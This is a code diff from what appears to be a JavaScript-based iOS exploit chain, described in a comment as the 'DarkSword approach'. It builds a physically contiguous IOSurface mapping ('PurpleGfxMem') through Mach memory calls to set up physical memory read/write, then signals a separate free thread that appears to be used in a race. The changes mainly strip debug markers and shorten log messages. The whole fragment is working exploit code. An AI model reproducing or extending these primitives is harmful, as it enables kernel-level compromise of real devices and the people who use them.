@@ -947,58 +947,47 @@
     fclose(fd);
   }
   function create_physically_contiguous_mapping(port, address, size) {
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031000000n); // "CPM01\0\0\0"
-    // Original DarkSword approach: PurpleGfxMem → physically contiguous MO
     let dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
     let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(size));
-    CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
+    res = CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
     let cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
-    CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
+    res = CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
     let surface = IOSurfaceCreate(dict);
     CFRelease(dict);
     if (surface == 0n) {
-      LOG("[-] IOSurfaceCreate PurpleGfxMem failed!!!");
+      LOG("[-] Failed to create surface!!!");
       exit(0n);
     }
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3032000000n); // "CPM02\0\0\0"
     let physical_mapping_address = IOSurfaceGetBaseAddress(surface);
     LOG("[+] physical_mapping_address: " + physical_mapping_address.hex());
     let memory_object = new_bigint();
     let kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), physical_mapping_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
     if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_make_memory_entry_64 failed: " + kr.hex());
+      LOG("[-] mach_make_memory_entry_64 failed!!!");
       exit(0n);
     }
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3033000000n); // "CPM03\0\0\0"
     let new_mapping_address = new_bigint();
     kr = mach_vm_map(mach_task_self(), get_bigint_addr(new_mapping_address), size, 0n, VM_FLAGS_ANYWHERE | VM_FLAGS_RANDOM_ADDR, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
     if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_vm_map for pc_address failed: " + kr.hex());
+      LOG("[-] mach_vm_map failed!!!");
       exit(0n);
     }
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3034000000n); // "CPM04\0\0\0"
-    // Do NOT call mprotect — original code doesn't, and it may break PurpleGfxMem mapping
     CFRelease(surface);
     uwrite64(port, memory_object);
     uwrite64(address, new_mapping_address);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3035000000n); // "CPM05\0\0\0"
   }
   function initialize_physical_read_write(contiguous_mapping_size) {
     pc_size = contiguous_mapping_size;
     create_physically_contiguous_mapping(get_bigint_addr(pc_object), get_bigint_addr(pc_address), pc_size);
     LOG("[+] pc_object: " + pc_object.hex());
     LOG("[+] pc_address: " + pc_address.hex());
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3036000000n); // "CPM06\0\0\0"
-    uwrite64(_marker_surface + 0x3F20n, pc_address);
     memset_pattern8(pc_address, get_bigint_addr(random_marker), pc_size);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3038000000n); // "CPM08\0\0\0" — after memset
     free_target = pc_address;
     free_target_size = pc_size;
     uwrite64(free_target_sync_ptr, free_target);
     uwrite64(free_target_size_sync_ptr, free_target_size);
     uwrite64(free_thread_start_ptr, 1n);
     uwrite64(go_sync_ptr, 1n);
-    uwrite64(_marker_surface + 0x3F08n, 0x4950573033000000n); // "IPW03\0\0\0" — physical read/write init done
   }
   let iov = calloc(1n, 0x10n);
   let pc_marker_buf = calloc(1n, 0x8n);
